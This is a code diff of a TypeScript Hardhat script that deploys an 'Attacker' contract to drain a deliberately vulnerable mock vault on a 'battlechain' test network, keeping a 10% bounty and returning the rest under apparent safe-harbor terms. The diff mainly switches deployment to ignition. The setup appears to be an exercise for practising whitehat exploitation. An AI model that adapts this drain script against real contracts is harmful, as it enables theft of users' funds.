@@ -8,77 +8,83 @@
 ///   5. Repeat until the vault is empty
 ///   6. Split the haul per Safe Harbor terms and walk away clean
 ///
-/// Prerequisites:
-///   PRIVATE_KEY      — stored in Hardhat keystore (run: just import-key)
-///   TOKEN_ADDRESS    — set in .env after running: just setup
-///   VAULT_ADDRESS    — set in .env after running: just setup
-///   RECOVERY_ADDRESS — set in .env (your wallet address)
+/// Reads:
+///   - MockToken      → from ignition deployment journal
+///   - VulnerableVault → from .bc_deployments.json (battlechain-lib-js tracker)
+///   - RECOVERY_ADDRESS → from .env (your wallet address)
 ///
 /// Usage:
-///   just attack
-///   (or: npx hardhat --network battlechain run scripts/attack.ts)
+///   npm run attack
 
-import { ethers } from "ethers";
+import { Contract } from "ethers";
 import { network } from "hardhat";
-import { verifyContract } from "./verifyContract.js";
 
-const SEED_AMOUNT = ethers.parseEther("100");
+import * as bc from "battlechain-lib-js";
+
+import AttackerModule from "../ignition/modules/Attacker.js";
+import TokenArtifact from "../artifacts/src/MockToken.sol/MockToken.json" with { type: "json" };
+import VaultArtifact from "../artifacts/src/VulnerableVault.sol/VulnerableVault.json" with { type: "json" };
+import TokenModule from "../ignition/modules/Token.js";
+
+const SEED_AMOUNT = 100n * 10n ** 18n; // 100 tokens
 const BOUNTY_BPS = 1_000n; // 10%
 
-const tokenAddress   = process.env["TOKEN_ADDRESS"];
-const vaultAddress   = process.env["VAULT_ADDRESS"];
-const recoveryAddress = process.env["RECOVERY_ADDRESS"];
-
-if (!tokenAddress)    throw new Error("TOKEN_ADDRESS not set in .env");
-if (!vaultAddress)    throw new Error("VAULT_ADDRESS not set in .env");
-if (!recoveryAddress) throw new Error("RECOVERY_ADDRESS not set in .env");
-
-const { ethers: hethers } = await network.connect({
-  network: "battlechain",
-  chainType: "l1",
-});
+const { ethers: hethers, ignition } = await network.getOrCreate();
 
 const [signer] = await hethers.getSigners();
+const chainId = Number((await hethers.provider.getNetwork()).chainId);
 
-const erc20ABI = ["function balanceOf(address) view returns (uint256)"];
-const token = new ethers.Contract(tokenAddress, erc20ABI, hethers.provider);
+// VulnerableVault from battlechain-lib-js tracker. Check this FIRST: if vault
+// isn't tracked, setup wasn't run, and re-running ignition.deploy below would
+// silently deploy a fresh (un-seeded) MockToken, leading to a confusing
+// failure mid-attack.
+const vault = bc.getTrackedContract("VulnerableVault", VaultArtifact.abi, signer, chainId);
+if (!vault) {
+  throw new Error(
+    "VulnerableVault address not tracked — run `npm run setup` first.",
+  );
+}
+const vaultAddress = await vault.getAddress();
 
-const vaultBefore = await token.balanceOf(vaultAddress);
-console.log("Vault balance before:", ethers.formatEther(vaultBefore), "tokens");
+// MockToken from ignition. ignition.deploy is idempotent: if the journal has
+// a previous deployment for this chainId, it returns the existing instance.
+const { token: tokenFromIgnition } = await ignition.deploy(TokenModule);
+const tokenAddress = await tokenFromIgnition.getAddress();
+const token = new Contract(tokenAddress, TokenArtifact.abi, signer);
+
+const recoveryAddress = process.env["RECOVERY_ADDRESS"];
+if (!recoveryAddress) {
+  throw new Error("RECOVERY_ADDRESS not set in .env");
+}
+
+const vaultBefore: bigint = await token["balanceOf"](vaultAddress);
+console.log(`Vault balance before: ${Number(vaultBefore / 10n ** 18n)} tokens`);
+
+// Deploy Attacker via ignition (vanilla deploy)
 console.log("Deploying attacker...");
-
-// Deploy Attacker
-const Attacker = await hethers.getContractFactory("Attacker");
-const attacker = await Attacker.connect(signer).deploy(
-  vaultAddress,
-  tokenAddress,
-  recoveryAddress,
-  BOUNTY_BPS
-);
-await attacker.waitForDeployment();
-const attackerAddress = await attacker.getAddress();
-console.log("Attacker deployed:", attackerAddress);
-
-const encodedAttackerArgs = ethers.AbiCoder.defaultAbiCoder()
-  .encode(["address", "address", "address", "uint256"], [vaultAddress, tokenAddress, recoveryAddress, BOUNTY_BPS])
-  .slice(2); // strip 0x
-await verifyContract({
-  address: attackerAddress,
-  contractFqn: "src/Attacker.sol:Attacker",
-  constructorArgs: [encodedAttackerArgs],
+const { attacker } = await ignition.deploy(AttackerModule, {
+  parameters: {
+    Attacker: {
+      vault: vaultAddress,
+      token: tokenAddress,
+      recoveryAddress,
+      bountyBps: BOUNTY_BPS,
+    },
+  },
 });
+const attackerAddress = await attacker.getAddress();
+console.log(`Attacker deployed: ${attackerAddress}`);
 
-// Execute
-const tx = await (attacker as ethers.Contract).attack(SEED_AMOUNT);
-await tx.wait();
+// Execute the attack
+await (await attacker["attack"](SEED_AMOUNT)).wait();
 
 // Tally
-const vaultAfter  = await token.balanceOf(vaultAddress);
-const bounty      = await token.balanceOf(signer.address);
-const returned    = await token.balanceOf(recoveryAddress);
+const vaultAfter: bigint = await token["balanceOf"](vaultAddress);
+const bounty: bigint = await token["balanceOf"](signer.address);
+const returned: bigint = await token["balanceOf"](recoveryAddress);
 
 console.log("\n--- Vault drained ---");
-console.log("Vault before:        ", ethers.formatEther(vaultBefore), "tokens");
-console.log("Vault after:         ", ethers.formatEther(vaultAfter), "tokens");
-console.log("Bounty kept:         ", ethers.formatEther(bounty), "tokens");
-console.log("Returned to protocol:", ethers.formatEther(returned), "tokens");
+console.log(`Vault before:         ${Number(vaultBefore / 10n ** 18n)} tokens`);
+console.log(`Vault after:          ${Number(vaultAfter / 10n ** 18n)} tokens`);
+console.log(`Bounty kept:          ${Number(bounty / 10n ** 18n)} tokens`);
+console.log(`Returned to protocol: ${Number(returned / 10n ** 18n)} tokens`);
